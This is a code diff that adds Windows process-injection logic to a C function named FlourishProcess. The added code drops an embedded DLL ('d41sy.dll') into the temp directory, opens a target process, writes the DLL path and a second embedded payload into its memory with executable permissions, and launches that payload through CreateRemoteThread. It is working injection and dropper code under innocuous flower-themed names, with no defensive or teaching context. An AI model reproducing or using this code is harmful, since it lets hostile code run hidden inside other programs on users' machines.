@@ -6,6 +6,38 @@
 
 BOOL FlourishProcess(DWORD pid)
 {
+    void* daisyBuffer = NULL;
+    DWORD daisySize = 0;
+    if (!FetchResource(IDR_DAISY, &daisyBuffer, &daisySize))
+    {
+        ReportFail(L"failed to load [IDR_DAISY] buffer");
+        return FALSE;
+    }
+    ReportInfo(L"found [d41sy.dll] with %u bytes", daisySize);
+    
+    WCHAR daisyPath[MAX_PATH];
+    if (GetTempPathW(MAX_PATH, daisyPath) == 0)
+    {
+        ReportFail(L"failed to get temp path: %lu", GetLastError());
+        return FALSE;
+    }
+    lstrcatW(daisyPath, L"d41sy.dll");
+    ReportInfo(L"dropping [d41sy.dll] to %ws", daisyPath);
+
+    HANDLE hFile = CreateFileW(daisyPath, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hFile != INVALID_HANDLE_VALUE)
+    {
+        DWORD written = 0;
+        WriteFile(hFile, daisyBuffer, daisySize, &written, NULL);
+        CloseHandle(hFile);
+        ReportBlossom(L"dropped [d41sy.dll] to %ws", daisyPath);
+    }
+    else
+    {
+        ReportFail(L"failed to drop [d41sy.dll]: %lu", GetLastError());
+        return FALSE;
+    }
+
     HANDLE process = OpenProcess(PROCESS_VM_OPERATION | PROCESS_VM_WRITE | PROCESS_CREATE_THREAD | PROCESS_QUERY_INFORMATION, FALSE, pid);
     if (!process)
     {
@@ -13,10 +45,29 @@ BOOL FlourishProcess(DWORD pid)
         return FALSE;
     }
 
+    SIZE_T pathSize = (lstrlenW(daisyPath) + 1) * sizeof(WCHAR);
+    LPVOID pathAddress = VirtualAllocEx(process, NULL, pathSize, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+    if (!pathAddress)
+    {
+        CloseHandle(process);
+        ReportFail(L"VirtualAllocEx failed for path in process %lu", pid);
+        return FALSE;
+    }
+
+    if (!WriteProcessMemory(process, pathAddress, daisyPath, pathSize, NULL))
+    {
+        VirtualFreeEx(process, pathAddress, 0, MEM_RELEASE);
+        CloseHandle(process);
+        ReportFail(L"WriteProcessMemory failed for path in process %lu", pid);
+        return FALSE;
+    }
+
     void* buffer = NULL;
     DWORD size = 0;
     if (!FetchResource(IDR_FLOURISH, &buffer, &size))
     {
+        VirtualFreeEx(process, pathAddress, 0, MEM_RELEASE);
+        CloseHandle(process);
         ReportFail(L"failed to load [flourish] buffer");
         return TRUE;
     }
@@ -26,6 +77,7 @@ BOOL FlourishProcess(DWORD pid)
     LPVOID address = VirtualAllocEx(process, NULL, size, MEM_RESERVE | MEM_COMMIT, PAGE_EXECUTE_READWRITE);
     if (!address)
     {
+        VirtualFreeEx(process, pathAddress, 0, MEM_RELEASE);
         CloseHandle(process);
         ReportFail(L"VirtualAllocEx failed for process %lu", pid);
         return FALSE;
@@ -33,22 +85,28 @@ BOOL FlourishProcess(DWORD pid)
 
     if (!WriteProcessMemory(process, address, buffer, size, NULL))
     {
+        VirtualFreeEx(process, pathAddress, 0, MEM_RELEASE);
+        VirtualFreeEx(process, address, 0, MEM_RELEASE);
         CloseHandle(process);
         ReportFail(L"WriteProcessMemory failed for process %lu", pid);
         return FALSE;
     };
 
-    HANDLE thread = CreateRemoteThread(process, NULL, 0, (LPTHREAD_START_ROUTINE)address, NULL, 0, NULL);
+    HANDLE thread = CreateRemoteThread(process, NULL, 0, (LPTHREAD_START_ROUTINE)address, pathAddress, 0, NULL);
     if (thread != NULL)
     {
         WaitForSingleObject(thread, INFINITE);
         CloseHandle(thread);
+        VirtualFreeEx(process, pathAddress, 0, MEM_RELEASE);
+        VirtualFreeEx(process, address, 0, MEM_RELEASE);
         CloseHandle(process);
         ReportSuccess(L"created remote thread for process %lu", pid);
         return TRUE;
     }
     
     ReportFail(L"CreateRemoteThread failed for process %lu", pid);
+    VirtualFreeEx(process, pathAddress, 0, MEM_RELEASE);
+    VirtualFreeEx(process, address, 0, MEM_RELEASE);
     CloseHandle(process);
     return FALSE;
 }
